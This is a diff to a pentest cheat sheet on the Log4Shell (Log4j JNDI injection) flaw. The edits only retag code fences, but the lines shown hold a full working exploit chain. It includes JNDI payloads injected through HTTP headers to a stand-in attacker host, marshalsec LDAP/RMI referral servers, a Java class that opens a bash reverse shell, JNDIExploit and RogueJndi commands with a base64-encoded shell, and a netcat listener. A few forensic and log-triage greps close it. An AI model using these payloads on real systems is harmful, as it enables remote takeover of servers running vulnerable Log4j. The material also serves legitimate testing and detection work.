@@ -58,7 +58,7 @@ ${jndi:ldap://attacker.oast.fun/a}
 {% endcode %}
 
 {% code title="HTTP headers" overflow="wrap" %}
-```text
+```http
 X-Api-Version: ${jndi:ldap://${hostName}.hdr.attacker.oast.fun/a}
 ```
 {% endcode %}
@@ -148,43 +148,43 @@ ${j${k8s:k5:-ndi}:ldap://attacker.oast.fun/a}
 <summary>Callback / Exploit Server Setup</summary>
 
 {% code title="marshalsec LDAP server" overflow="wrap" %}
-```text
+```bash
 java -cp marshalsec-0.0.3-SNAPSHOT-all.jar marshalsec.jndi.LDAPRefServer "http://ATTACKER:8888/#Exploit" 1389
 ```
 {% endcode %}
 
 {% code title="marshalsec RMI server" overflow="wrap" %}
-```text
+```bash
 java -cp marshalsec-0.0.3-SNAPSHOT-all.jar marshalsec.jndi.RMIRefServer "http://ATTACKER:8888/#Exploit" 1099
 ```
 {% endcode %}
 
 {% code title="Host the class" overflow="wrap" %}
-```text
+```bash
 javac Exploit.java -source 8 -target 8 ; python3 -m http.server 8888
 ```
 {% endcode %}
 
 {% code title="RCE gadget" overflow="wrap" %}
-```text
+```java
 public class Exploit { static { try { Runtime.getRuntime().exec(new String[]{"/bin/bash","-c","bash -i >& /dev/tcp/ATTACKER/4444 0>&1"}); } catch(Exception e){} } }
 ```
 {% endcode %}
 
 {% code title="One-shot toolkit" overflow="wrap" %}
-```text
+```bash
 java -jar JNDIExploit-1.4-SNAPSHOT.jar -i ATTACKER -p 8080
 ```
 {% endcode %}
 
 {% code title="Post-mitigation gadgets" overflow="wrap" %}
-```text
+```bash
 java -jar rogue-jndi/target/RogueJndi-1.1.jar --command "bash -c {echo,YmFzaCAtaQ==}|{base64,-d}|{bash,-i}" --hostname ATTACKER
 ```
 {% endcode %}
 
 {% code title="Reverse-shell catcher" overflow="wrap" %}
-```text
+```bash
 nc -lvnp 4444
 ```
 {% endcode %}
@@ -208,13 +208,13 @@ User-Agent: ${jndi:ldap://ua.attacker.oast.fun/a}
 {% endcode %}
 
 {% code title="Proxy/LB layer" overflow="wrap" %}
-```text
+```http
 X-Forwarded-For: ${jndi:ldap://xff.attacker.oast.fun/a}
 ```
 {% endcode %}
 
 {% code title="Auth header" overflow="wrap" %}
-```text
+```http
 Authorization: Basic ${jndi:ldap://authz.attacker.oast.fun/a}
 ```
 {% endcode %}
@@ -328,19 +328,19 @@ ${jndi:ldap://ATTACKER/TomcatBypass/Command/Base64/...} or /GroovyBypass/...
 {% endcode %}
 
 {% code title="Version forensics on host" overflow="wrap" %}
-```text
+```bash
 find / -name 'log4j-core-*.jar' 2>/dev/null ; unzip -p log4j-core-*.jar META-INF/MANIFEST.MF | grep -i version
 ```
 {% endcode %}
 
 {% code title="Log triage / IR" overflow="wrap" %}
-```text
+```bash
 grep -rIE '\$\{jndi:(ldap|ldaps|rmi|dns|iiop|corba|nis|nds)' /var/log
 ```
 {% endcode %}
 
 {% code title="Dependency hunting" overflow="wrap" %}
-```text
+```bash
 grep -lr log4j ~/.m2 ; jdeps --list-deps app.jar ; mvn dependency:tree | grep log4j
 ```
 {% endcode %}
